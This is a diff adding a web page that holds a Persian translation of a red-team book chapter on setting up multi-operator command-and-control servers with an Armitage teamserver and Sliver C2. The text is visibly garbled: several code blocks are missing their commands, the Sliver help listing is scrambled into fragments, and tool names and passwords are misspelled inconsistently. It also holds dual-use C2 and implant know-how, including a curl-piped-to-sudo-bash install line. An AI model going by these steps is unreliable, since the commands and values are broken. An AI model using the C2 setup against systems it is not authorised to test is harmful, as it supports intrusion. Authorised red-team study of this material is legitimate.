@@ -1,0 +1,318 @@
+<!DOCTYPE html>
+<html lang="fa" dir="rtl" data-theme="light">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>ترجمهٔ فصل ۱۱ · پیکربندی C2 چندکاربره — مهندسی تیم سرخ</title>
+  <meta name="description" content="ترجمهٔ کامل فارسی فصل ۱۱ کتاب Red Team Engineering نوشتهٔ Casey Erdmann: پیکربندی C2 چندکاربره (Multiplayer C2 Configuration).">
+  <meta name="author" content="gray-deer">
+  <meta name="theme-color" content="#9e2a22">
+  <meta property="og:title" content="ترجمهٔ فصل ۱۱ · پیکربندی C2 چندکاربره — مهندسی تیم سرخ">
+  <meta property="og:description" content="ترجمهٔ کامل فارسی فصل ۱۱ کتاب Red Team Engineering نوشتهٔ Casey Erdmann: پیکربندی C2 چندکاربره (Multiplayer C2 Configuration).">
+  <meta property="og:type" content="website">
+  <link rel="icon" href="../assets/img/favicon.svg" type="image/svg+xml">
+  <link rel="stylesheet" href="../assets/css/style.css">
+  <script>document.documentElement.classList.add("js");try{var t=localStorage.getItem("rte-theme");if(t==="dark"||t==="light")document.documentElement.dataset.theme=t;}catch(err){}</script>
+</head>
+<body class="page-translation">
+  <a class="skip-link" href="#main">پرش به محتوای اصلی</a>
+  <div class="paper-bg" aria-hidden="true"></div>
+  <div class="read-progress" aria-hidden="true"><i id="readBar"></i></div>
+
+  <header class="site-head" id="siteHead">
+    <div class="container head-inner">
+      <a class="brand" href="../index.html" aria-label="مهندسی تیم سرخ — خانهٔ کتاب">
+        <span class="brand-mark"><svg class="rte-mark" viewBox="0 0 32 32" fill="none" aria-hidden="true"><path d="M16 3.5 5.8 7.6v6.9c0 6 4.6 10.6 10.2 12.8 5.6-2.2 10.2-6.8 10.2-12.8V7.6z" stroke="currentColor" stroke-width="2" stroke-linejoin="round"/><path d="m12 11.5 4.5 4.5-4.5 4.5M17 20.5h3.5" stroke="currentColor" stroke-width="2.1" stroke-linecap="round" stroke-linejoin="round"/></svg></span>
+        <span class="brand-text">
+          <b>مهندسی تیم سرخ</b>
+          <small lang="en" dir="ltr">RED TEAM ENGINEERING · FA</small>
+        </span>
+      </a>
+      <nav class="site-nav" id="siteNav" aria-label="ناوبری اصلی"><a href="../index.html">خانهٔ کتاب</a><a href="../translation/index.html" class="active" aria-current="page">متن کتاب</a><a href="../index.html#roadmap">فصل‌ها</a><a href="../labs.html">آزمایشگاه‌ها</a><a href="../resources.html">منابع و واژه‌نامه</a></nav>
+      <div class="head-actions">
+        <a class="lib-link" href="../../../index.html" title="بازگشت به کتابخانهٔ gray-deer"><svg class="ico" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M5 12h14M13 6l6 6-6 6"/></svg><span>کتابخانه</span></a>
+        <button class="icon-btn" id="themeToggle" type="button" aria-label="تغییر تم روشن و تیره" title="تغییر تم">
+          <span class="ico-sun"><svg class="ico" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><circle cx="12" cy="12" r="4"/><path d="M12 2v2M12 20v2M2 12h2M20 12h2M5 5l1.5 1.5M17.5 17.5 19 19M19 5l-1.5 1.5M6.5 17.5 5 19"/></svg></span><span class="ico-moon"><svg class="ico" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M20 14.5A8.5 8.5 0 0 1 9.5 4 8.5 8.5 0 1 0 20 14.5Z"/></svg></span>
+        </button>
+        <button class="icon-btn nav-btn" id="navToggle" type="button" aria-label="باز و بسته کردن منو" aria-expanded="false" aria-controls="siteNav"><svg class="ico" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M4 7h16M4 12h16M4 17h16"/></svg></button>
+      </div>
+    </div>
+  </header>
+
+  <main id="main">
+
+    <div class="container chapter-layout">
+      <aside class="chapter-side translation-side"><details class="side-details" open><summary><span>فهرست ترجمهٔ کامل</span><span class="side-count">۱۵ واحد</span></summary><p class="side-label">شروع</p><nav class="side-nav"><a href="index.html"><span class="side-no">§</span><span>دربارهٔ ترجمه و فهرست</span></a></nav><p class="side-label">پیش‌درآمد · پیش‌درآمد</p><nav class="side-nav"><a href="front.html"><span class="side-no">§</span><span>پیش‌گفتار و مقدمه</span></a><a href="ch00.html"><span class="side-no">۰۰</span><span>ابزارهای حرفهٔ تهاجمی</span></a></nav><p class="side-label">بخش ۰۱ · توسعهٔ امنیت تهاجمی</p><nav class="side-nav"><a href="ch01.html"><span class="side-no">۰۱</span><span>بهره‌برداری از برنامه‌های وب</span></a><a href="ch02.html"><span class="side-no">۰۲</span><span>حملات احراز هویت</span></a><a href="ch03.html"><span class="side-no">۰۳</span><span>توسعه و توزیع بدافزار سفارشی</span></a></nav><p class="side-label">بخش ۰۲ · مهندسی امنیت تهاجمی</p><nav class="side-nav"><a href="ch04.html"><span class="side-no">۰۴</span><span>خودکارسازی استقرار زیرساخت امنیت تهاجمی</span></a><a href="ch05.html"><span class="side-no">۰۵</span><span>کاربست مبانی شبکه در پیاده‌سازی C2</span></a><a href="ch06.html"><span class="side-no">۰۶</span><span>تونل‌زنی معکوس VPN</span></a><a href="ch07.html"><span class="side-no">۰۷</span><span>مدیریت زیرساخت برای عملیات امنیت تهاجمی</span></a></nav><p class="side-label">بخش ۰۳ · امنیت تهاجمی در دنیای واقعی</p><nav class="side-nav"><a href="ch08.html"><span class="side-no">۰۸</span><span>بهره‌برداری با Metasploit</span></a><a href="ch09.html"><span class="side-no">۰۹</span><span>استقرار جعبهٔ رهاسازی (Dropbox)</span></a><a href="ch10.html"><span class="side-no">۱۰</span><span>حملهٔ فیشینگ با تغییردهنده‌های C2</span></a><a href="ch11.html" class="current" aria-current="page"><span class="side-no">۱۱</span><span>پیکربندی C2 چندکاربره</span></a></nav><p class="side-label">منابع · منابع و نمایه</p><nav class="side-nav"><a href="resources.html"><span class="side-no">م</span><span>منابع</span></a><a href="subject-index.html"><span class="side-no">ن</span><span>نمایهٔ موضوعی</span></a></nav><p class="side-label">مسیرهای دیگر</p><nav class="side-nav"><a href="../index.html"><span class="side-no">⌂</span><span>خانهٔ کتاب و نقشهٔ راه</span></a><a href="../labs.html"><span class="side-no">⚗</span><span>۸ آزمایشگاه تعاملی</span></a><a href="../resources.html"><span class="side-no">☰</span><span>منابع و واژه‌نامه</span></a></nav></details></aside>
+      <article class="chapter translation-page" data-chapter="ch11" data-chapter-title="پیکربندی C2 چندکاربره">
+        <nav class="crumbs" aria-label="مسیر صفحه"><a href="../index.html">خانهٔ کتاب</a><span>/</span><a href="index.html">ترجمهٔ کامل</a><span>/</span><a href="index.html#part-3">بخش ۰۳ · امنیت تهاجمی در دنیای واقعی</a><span>/</span><span>فصل ۱۱</span></nav>
+
+        <header class="chapter-head">
+          <div class="chapter-kicker"><span class="pill pill-crimson">ترجمهٔ کامل · فصل ۱۱ از ۱۱</span><span class="pill">بخش ۳ · امنیت تهاجمی در دنیای واقعی</span></div>
+          <p class="chapter-en" lang="en" dir="ltr">Chapter 11 · Multiplayer C2 Configuration</p>
+          <h1>پیکربندی C2 چندکاربره</h1>
+          <p class="chapter-tagline">teamserver برای Cobalt Strike و Armitage، اتصال و تعامل چند اپراتور، و حالت چندنفرهٔ Sliver C2</p>
+          <div class="chapter-actions"><button type="button" class="btn btn-ink js-complete" data-complete="ch11"><svg class="ico" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="m5 12.5 4.5 4.5L19 7.5"/></svg> علامت‌گذاری به‌عنوان خوانده‌شده</button><span class="read-time"><svg class="ico" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><circle cx="12" cy="12" r="9"/><path d="M12 7v5l3.5 2"/></svg> حدود ۱۹ دقیقه · ۳٬۲۹۱ کلمه</span></div>
+          <p class="translation-credit-line"><svg class="ico" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M4 5.5A2.5 2.5 0 0 1 6.5 3H20v15H6.5A2.5 2.5 0 0 0 4 20.5z"/><path d="M4 20.5A2.5 2.5 0 0 1 6.5 18H20v3H6.5A2.5 2.5 0 0 1 4 20.5Z"/></svg> ترجمهٔ فارسی با ذکر نام نویسنده · نویسندهٔ کتاب: <b lang="en" dir="ltr">Casey Erdmann</b> · <a href="index.html">دربارهٔ ترجمه</a></p>
+        </header>
+
+        
+        
+        <details class="toc-box reveal translation-toc-box" open>
+          <summary><svg class="ico" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M4 5.5A2.5 2.5 0 0 1 6.5 3H20v15H6.5A2.5 2.5 0 0 0 4 20.5z"/><path d="M4 20.5A2.5 2.5 0 0 1 6.5 18H20v3H6.5A2.5 2.5 0 0 1 4 20.5Z"/></svg> در این فصل می‌خوانید</summary>
+          <ol class="toc-box-list"><li><a href="#sec-1">سرور تیم Cobalt Strike و Armitage</a></li><li><a href="#sec-2">راه اندازی پایگاه داده و تیم سرور Metasploit</a></li><li><a href="#sec-3">اتصال به تیم سرور با آرمیتاژ</a></li><li><a href="#sec-4">تعامل با تیم سرور</a></li><li><a href="#sec-5">حالت چند نفره برای Sliver C2</a></li><li><a href="#sec-6">نصب Sliver C2</a></li><li><a href="#sec-7">پیکربندی حالت چند نفره</a></li><li><a href="#sec-8">دریافت پاسخ به تماس با Sliver C2</a></li></ol>
+        </details>
+        <div class="translation-body"><p>پیکربندی‌های چند کاربره C2 مانند سرورهای تیم، یک رابط مشترک را ارائه می‌کنند که اعضای تیم می‌توانند از راه دور به هم متصل شوند، اقدامات خود را هماهنگ کنند، سیستم‌های در معرض خطر را مدیریت کنند و اطلاعات را در زمان واقعی تبادل کنند. این پیکربندی‌ها اغلب با اصطلاحات بازی مانند حالت چند نفره توصیف می‌شوند، و درست است که می‌توانند در زمینه بازی‌های Capture the Flag (CTF) سرگرم‌کننده باشند. اما اشتباه نکنید: هنگامی که به درستی استفاده می شود، پیکربندی های قدرتمندی برای همکاری های تیمی هستند. بسیاری از آنها نیز آزمایش شده و آماده عملیات امنیتی تهاجمی در دنیای واقعی هستند. در این فصل آخر، با دو ابزار C2 که گزینه‌های چند کاربره را پیاده‌سازی می‌کنند، کار کنید: تیم سرور (که توسط Cobalt Strike و Armitage استفاده می‌شود) و Sliver C2.</p>
+<p>برای این تنظیمات، شما دوباره از تنظیمات پایه-c2 Terraform (https://github.com/3ndG4me/Offensive-SecurityEngineering/tree/master/base-c2) استفاده خواهید کرد. این پیکربندی‌ها باید قبلاً پورت‌های لازم را روی سرور C2 شما باز کرده باشند تا سرویس‌های شما برای راه‌اندازی چند کاربره نمایش داده شود.</p>
+<h2 id="sec-1">سرور تیم Cobalt Strike و Armitage</h2>
+<p>شما با teamserver شروع می کنید، یک ابزار خط فرمان ساده که اساساً تمام پیچیدگی ها را برای شما برطرف می کند. اگر با Cobalt Strike آشنا هستید، ممکن است از قبل ابزار teamserver را بشناسید. Cobalt Strike (https://www.cobaltstrike.com)، یک کیت ابزار شبیه سازی متخاصم پولی که با چارچوب Metasploit سازگار است، ایمپلنت های سفارشی، تکنیک های فرار، تولید اسناد کلان و موارد دیگر را ارائه می دهد. اگرچه قدرتمند است، اما ساده ترین ابزار برای استفاده نیست، و گران است و بودجه شرکت ها و مشاوره های امنیتی را هدف قرار می دهد.</p>
+<p>Cobalt Strike آزمایش ها و مجوزهایی را برای رویدادهای آموزشی و مسابقات CTF و همچنین یک جایگزین منبع باز به نام آرمیتاژ (https://github.com/rsmudge/armitage) ارائه می دهد. با این حال، آرمیتاژ از سال 2015 به‌روزرسانی نشده است و بسیاری از ویژگی‌های برتر Cobalt Strike (منبع بسته) را ندارد. مزیت اصلی آن - ارائه یک رابط کاربری گرافیکی در بالای Metasploit Framework با اتوماسیون و ویژگی های اضافی - تا حد زیادی منسوخ است مگر اینکه از نسخه پیش از MSF4 Metasploit استفاده کنید. با وجود این محدودیت‌ها، آرمیتاژ عملکرد سرور تیم Cobalt Strike را حفظ می‌کند، و بنابراین به شما این فرصت را می‌دهد تا بدون نیاز به دریافت مجوز آزمایشی، پیکربندی یک زیرساخت چند کاربره سازگار با Cobalt Strike را تمرین کنید.</p>
+<p>ابزار teanserver به طور پیش‌فرض روی Kali Linux نصب شده است و اگر از منابع ارائه شده در مخزن کتاب استفاده می‌کنید، باید در سرور C2 شما در دسترس باشد. در غیر این صورت، می توانید از نصب استاندارد Kali Linux استفاده کنید یا به سادگی Armitage را از مخازن پیش فرض Kali Linux apt نصب کنید.</p>
+<h2 id="sec-2">راه اندازی پایگاه داده و تیم سرور Metasploit</h2>
+<p>برای چرخش یک سرور تیم، ابتدا مطمئن شوید که پایگاه داده Metasploit شما با اجرای msfdb init مقداردهی اولیه شده است. از آنجا، تنها کاری که باید انجام دهید این است که مطمئن شوید پورتی که می‌خواهید روی آن اجرا شود در معرض نمایش است (در این مورد پورت 55553) و هم آدرس IP عمومی گوش‌دهنده و هم کلید احراز هویت مشترک را که تیم شما برای دسترسی به سرور استفاده می‌کند، ارائه دهید:</p>
+<p>ec2-user@kali:~$ msfdb init ec2-user@kali:~$ sudo teamserver 172.31.38.235 lLolhax [*] تولید گواهی X509 و فروشگاه کلید (برای SSL)</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">[*] Starting RPC daemon
+[*] MSGRPC starting on 127.0.0.1:55554 (NO SSL):Msg . . .
+[*] MSGRPC background at 2020-04-19 08:51:52 +0000 . . .
+[*] sleeping for 20s (to let msfrpcd initialize)
+[*] Starting Armitage team server
+[*] Use the following connection details to connect your clients:
+    Host: 172.31.38.235
+    Port: 55553
+    User: msf
+    Pass: lolhax
+
+[*] Fingerprint (check for this string when you connect):
+    a14a06cf635b56e0e037bbadacb78ad196e513a75
+[+] feel free to connect now, Armitage is ready for collaboration</code></pre></div>
+<p>در یک تعامل واقعی، مطمئن شوید که 172.31.38.235 را با آدرس IP خارجی خود و lothax را با یک رمز عبور بسیار امن تر جایگزین کنید.</p>
+<p>تیم سرور در حال اجرا چارچوب Metasploit را راه اندازی می کند، شبح RPC را به گونه ای پیکربندی می کند که چندین کاربر بتوانند از طریق رابط آرمیتاژ به آن دسترسی داشته باشند و سپس سرور تیم را راه اندازی می کند تا یک هش اثر انگشت در اختیار شما قرار دهد. می توانید این مقدار هش را همراه با رمز عبور با هم تیمی های خود به اشتراک بگذارید. هش به عنوان یک اعتبارسنجی ثانویه عمل می کند که به کاربران اجازه می دهد بدانند که به سرور صحیح متصل می شوند. این بهترین روش به محافظت در برابر حملات انسان میانی کمک می کند، زمانی که یک سرویس ممکن است محدودیت های خودکار بیشتری نداشته باشد. این شبیه به روش کار پروژه نمک است. شما فقط آن را به صورت دستی در اینجا پیاده سازی می کنید.</p>
+<h2 id="sec-3">اتصال به تیم سرور با آرمیتاژ</h2>
+<p>با اجرای سرور تیم شما، می توانید با یک کلاینت آرمیتاژ ارتباط برقرار کنید. از آنجایی که سرور شما بر روی یک سرور C2 در معرض اینترنت عمومی کار می کند، می توانید از هر سیستم متصل به اینترنت به آن متصل شوید. تا زمانی که یک سیستم لینوکس محلی Kali راه اندازی کرده اید، می توانید دستور armitage را به این صورت اجرا کنید:</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">root@kali:~#
+Picked up _JAVA_OPTIONS: -Dawt.useSystemAAFontSettings=on -Dswing.aatext=true</code></pre></div>
+<p>هنگامی که آرمیتاژ شروع می شود، یک اعلان ورود خواهید دید. این درخواست معمولاً با پارامترهایی که برای اتصال به یک نمونه آرمیتاژ در حال اجرا به صورت محلی نیاز دارید از قبل پر می شود، بنابراین باید آن مقادیر را با نمونه راه دور سرور تیم خود جایگزین کنید. نام دامنه خود را وارد کنید (یا آدرس IP میزبان راه دور اگر دامنه ندارید)؛ پورت 55553; نام کاربری پیش فرض، msf. و در نهایت، رمز عبوری که برای سرور تیم تعیین کرده اید (شکل 11-1 را ببینید). برای ادامه روی Connect کلیک کنید.</p>
+<figure class="md-figure"><img src="../assets/img/figures/rte-448_1.png" alt="شکل 11-1: اتصال به کلاینت آرمیتاژ" loading="lazy" decoding="async"><figcaption>شکل 11-1: اتصال به کلاینت آرمیتاژ</figcaption></figure>
+<p>اگر احراز هویت موفقیت‌آمیز باشد، سرور از شما می‌خواهد قبل از ادامه، صحت هش اثر انگشت را تأیید کنید (شکل 11-2 را ببینید). روی Yes کلیک کنید.</p>
+<figure class="md-figure"><img src="../assets/img/figures/rte-449_1.png" alt="شکل 11-2: بررسی اثر انگشت سرور تیم" loading="lazy" decoding="async"><figcaption>شکل 11-2: بررسی اثر انگشت سرور تیم</figcaption></figure>
+<p>در مرحله بعد، همانطور که در شکل 11-3 نشان داده شده است، از شما خواسته می شود که یک نام مستعار ارائه دهید. به این ترتیب هم تیمی هایتان شما را شناسایی می کنند. این می تواند نام واقعی شما، دسته هکر یا هر رشته شخصیت دیگری باشد که می خواهید. روی OK کلیک کنید.</p>
+<figure class="md-figure"><img src="../assets/img/figures/rte-449_2.png" alt="شکل 11-3: اضافه کردن نام مستعار سرور تیم شما" loading="lazy" decoding="async"><figcaption>شکل 11-3: اضافه کردن نام مستعار سرور تیم شما</figcaption></figure>
+<p>اکنون به سرور تیم آرمیتاژ وارد شده اید و باید تأیید را در کنسول مشاهده کنید:</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">01/19 09:57:11 *** 3ndG4me joined</code></pre></div>
+<h2 id="sec-4">تعامل با تیم سرور</h2>
+<p>در سرور C2 خود، می توانید ببینید که 3ndc4me به سرور تیم شما متصل شده است:</p>
+<p>ec2-user@kali:~$ sudo teamserver 172.31.38.235 lolhax</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">[*] Generating X509 certificate and keystore (for SSL)
+[*] Starting RPC daemon
+[*] MSGRPC starting on 127.0.0.1:55554 (NO SSL):Msg . . .
+[*] MSGRPC background at 2020-04-19 08:51:52 +0000 . . .
+[*] sleeping for 20s (to let msfrpcd initialize)
+[*] Starting Armitage team server
+[*] Use the following connection details to connect your clients:
+    Host: 172.31.38.235
+    Port: 55553
+    User: msf
+    Pass: lolhax
+
+[*] Fingerprint (check for this string when you connect):
+    a14a06cf635b56e0e037bbadacb78ad196e513a75
+[+] feel free to connect now, Armitage is ready for collaboration
+[+] 3ndG4me joined</code></pre></div>
+<p>در این مرحله، می توانید از ویژگی Event Log برای چت با اعضای تیم استفاده کنید (شکل 11-4 را ببینید).</p>
+<figure class="md-figure"><img src="../assets/img/figures/rte-451_1.png" alt="شکل 11-4: گزارش رویداد آرمیتاژ و چت سرور تیم" loading="lazy" decoding="async"><figcaption>شکل 11-4: گزارش رویداد آرمیتاژ و چت سرور تیم</figcaption></figure>
+<p>همچنین می توانید از Metasploit برای بهره برداری از یک سیستم استفاده کنید. اگر موفق باشید، آن سیستم آسیب‌دیده در رابط نمایش داده می‌شود تا هر عضو تیم متصل با آن تعامل داشته باشد. این برای یک تیم قرمز عالی است: یک مهندس می‌تواند سرور را پیکربندی کند در حالی که یک اپراتور اکسپلویت را انجام می‌دهد، و سپس اپراتور دیگری می‌تواند اکسپلویت شده را تصاحب کند.</p>
+<p>سیستم برای تمرکز بر پس از بهره برداری در حالی که اپراتور اول به بهره برداری از سیستم بعدی روی می آورد. این ترتیب می‌تواند گردش‌های کاری نسبتاً خلاقانه و کارآمد را با تمرکز اعضای مختلف تیم بر روی نقش‌های عملیاتی مختلف در سراسر زنجیره کشتن یک مدل تهدید، فراهم کند.</p>
+<p>اکنون مشاهده کرده‌اید که استفاده از آرمیتاژ با teanserver چگونه کار می‌کند، اما اگر می‌خواهید جایگزین متن‌باز و مدرن‌تری داشته باشید، چه؟ وارد چارچوب Sliver C2 شوید.</p>
+<h2 id="sec-5">حالت چند نفره برای Sliver C2</h2>
+<p>در حالی که Armitage و Cobalt Strike مستقیماً با چارچوب Metasploit برای بهره برداری اولیه (با اینکه Armitage یک رابط کاربری گرافیکی واقعی در بالای Metasploit است) یکپارچه می شوند، Sliver C2 (https://github.com/BishopFox/sliver) کاملاً بر روی post-exploitation تمرکز می کند. گفته شد، Sliver C2 با Metasploit سازگار است زیرا می تواند از بارهای تولید شده توسط Metasploit استفاده کند و بارهای Meterpreter را به حافظه تزریق کند.</p>
+<p>Sliver C2 که در Go ساخته شده است، قابلیت‌های بسیار قدرتمندی را برای ایمپلنت و سرور فراهم می‌کند. ایمپلنت های Sliver دارای تکنیک های مبهم سازی قوی و کامپایل پویا در C2 هستند، اما البته هنوز کاملاً منبع باز هستند. این به این معنی است که نسخه جدید Sliver C2 ممکن است برای مدت کوتاهی EDR را دور بزند، اما این پنجره تقریباً به همان سرعتی که باز می‌شود بسته می‌شود. با این حال، مانند محموله‌های Meterpreter، ایمپلنت‌های Sliver همچنان می‌توانند EDR را با تکنیک‌های مناسب دور بزنند (حداقل تا زمان نوشتن این مقاله، اما به یاد داشته باشید که ابزار C2 یک چشم‌انداز همیشه در حال تکامل است، به همین دلیل است که شما باید بتوانید خودتان بنویسید!).</p>
+<p>اگرچه خود یک چارچوب بهره برداری نیست، اما Sliver یک کیت ابزار موثر پس از بهره برداری است. در حالی که ابزارهای داخلی آن برای پس از بهره برداری به اندازه ابزارهای فریمورک هایی مانند Metasploit و Empire قوی نیستند، اما با کارایی هدفمند آن را جبران می کند. Sliver یک انتخاب فوق العاده برای عملیات های تیم قرمز با برنامه ریزی دقیق و با دقت اجرا شده است.</p>
+<h2 id="sec-6">نصب Sliver C2</h2>
+<p>برای پیکربندی یک نمونه چندنفره، ابتدا باید آخرین باینری های سرور پیش کامپایل و کلاینت را از https://github.com/BishopFox/shiver, دانلود کرده و آنها را از حالت فشرده خارج کرده و اجرا کنید:</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">    Inflating: sliver-server
+
+sliver-server sliver-server_linux.zip</code></pre></div>
+<ul><li><span class="li-text">همچنین می‌توانید از روش نصب پیشنهادی Sliver استفاده کنید</span></li></ul>
+<p>اجرای دستور curl https://sliver.sh/install | سودو بش. فقط به یاد داشته باشید که به منبع صحیح اعتماد کنید، اما همیشه باید یک اسکریپت را قبل از استفاده از curl برای لوله کردن آن در bash بخوانید. در هر صورت، تا زمانی که نصب شما با موفقیت انجام شود، Sliver CLI به شما نمایش داده می شود:</p>
+<p>r—(ریشه کالی)-[~]</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">.------..------..------..------..------..------.
+|S.--. ||L.--. ||I.--. ||V.--. ||E.--. ||R.--. |
+| :/\: || :/\: || (\/) || :(): || (\/) || :(): |
+| :\/: || (__) || :\/: || ()() || :\/: || ()() |
+| '--'S|| '--'L|| '--'I|| '--'V|| '--'E|| '--'R|</code></pre></div>
+<p>"تس آی ت"</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">All hackers gain hidden agenda
+[*] Server v1.5.43 - e116a5ec3d26e8582348a29cfd251f915ce4a405
+[*] Welcome to the sliver shell, please type 'help' for options</code></pre></div>
+<p>از اینجا می‌توانید راهنما را برای بررسی همه گزینه‌ها اجرا کنید:</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">[server] sliver &gt;
+
+Commands:
+=========</code></pre></div>
+<p>پاک کردن پاک کردن صفحه نمایش خروج از پوسته کمک به استفاده از 'help [command]' برای کمک به فرمان نظارت بر تهدید پلتفرم های اینتل برای Sliver implants wg-config ایجاد پیکربندی مشتری WireGuard جدید wg-portfwd پورت های فهرست ارسال شده توسط WireGuard tun رابط wg-socks لیست جوراب ها در سرورها xvnq گوش دادن</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">Generic:
+========</code></pre></div>
+<p>نام مستعار فهرست نام‌های مستعار فعلی armory دانلود و نصب خودکار برنامه‌های افزودنی/پس‌زمینه مستعار پس‌زمینه یک جلسه فعال بیکن‌ها مدیریت سازنده‌های بیکن فهرست سازندگان خارجی قناری‌ها فهرست قناری‌های تولید شده قبلی</p>
+<p>جلسات تنظیمات مدیریت جلسه مدیریت تنظیمات سرویس گیرنده مرحله شنونده شروع وظایف شنونده مرحله‌ای به‌روزرسانی مدیریت وظیفه Beacon بررسی به‌روزرسانی‌ها استفاده کنید تغییر جلسه فعال یا نسخه beacon نمایش وب‌سایت‌های اطلاعات نسخه نمایش محتوای ثابت (استفاده شده با HTTP C2) wg شروع یک شنونده WireGuard</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">Multiplayer:
+============</code></pre></div>
+<p>kick-operator لگد زدن به اپراتور از سرور</p>
+<p>فعال کردن حالت چند نفره new-operator ایجاد یک اپراتور جدید اپراتورهای فایل پیکربندی اپراتورها را مدیریت کنید</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">For even more information, please see our wiki:
+https://github.com/BishopFox/sliver/wiki</code></pre></div>
+<h2 id="sec-7">پیکربندی حالت چند نفره</h2>
+<p>نگرانی اصلی شما بخش چند نفره است. حالت چند نفره زمانی مفید است که می خواهید با چند هم تیمی کار کنید یا به سادگی از سیستم محلی خود بدون نیاز به اتصال SSH به سرور کار کنید. برای شروع یک نمونه چند نفره، دستور زیر را اجرا کنید:</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">sliver &gt;
+[*] Multiplayer mode enabled!</code></pre></div>
+<p>این دستور به صورت پیش فرض سروری را روی پورت 31337 راه اندازی می کند. قبل از اینکه بتوانید به سرور چند نفره بپیوندید، همچنین باید با وارد کردن نام اپراتور و به دنبال آن نام میزبان یا آدرس IP عمومی سرور C2 خود، یک "بازیکن" جدید تعریف کنید:</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">sliver &gt;
+
+[*] Generating new client certificate, please wait ...
+[*] Saved new client config to: /home/ec2-user/3ndG4me_test-c2.injection.sh.cfg</code></pre></div>
+<p>این دستور یک فایل پیکربندی جدید ایجاد می کند که می توانید با هم تیمی های خود به اشتراک بگذارید. این اساساً یک گواهی احراز هویت است که به شخصی اجازه می دهد تا به عنوان یک کاربر که توسط سرور پیکربندی و شناسایی شده است، بپیوندد. قبل از اینکه کلاینت Sliver را پیکربندی کنید، فایل پیکربندی را کپی کنید:</p>
+<p>user@kali:~$ sudo cat 3ndG4me_test-c2.injection.sh.cfg</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">{"operator":"3ndG4me","host":"test-
+c2.injection.sh","lport":31337,"ca_certificate":"
+-----BEGIN CERTIFICATE-----
+...</code></pre></div>
+<p>این گواهی را در سیستم محلی خود ذخیره کنید. سپس باینری کلاینت را به همان روشی که باینری سرور را دانلود کردید دانلود کنید. با این حال، این بار، شما آن را در سیستم محلی خود نصب می کنید، پس حتما این کار را انجام دهید</p>
+<p>آن را برای سیستم عامل صحیح دانلود کنید. اگر از لینوکس استفاده می کنید، بسته s/iver-client_linux.zip را از بخش انتشار در Sliver GitHub دانلود کنید.</p>
+<p>سپس پیکربندی کلاینت را وارد کرده و کلاینت Sliver را اجرا کنید:</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">$
+$</code></pre></div>
+<p>این برای راه اندازی است! شما اکنون به عنوان یک کاربر در حالت چند نفره برای Sliver C2 ایجاد شده‌اید. اتصالات سمت سرور را بررسی کنید، و باید ببینید که پخش کننده شما مانند تیم سرور قبلی متصل شده و آنلاین است:</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">sliver &gt;
+
+[*] Multiplayer mode enabled!
+
+sliver &gt;
+
+[*] Generating new client certificate, please wait ...
+[*] Saved new client config to: /home/ec2-user/3ndG4me_test-c2.injection.sh.cfg
+
+[*] 3ndG4me has joined the game
+
+sliver &gt;</code></pre></div>
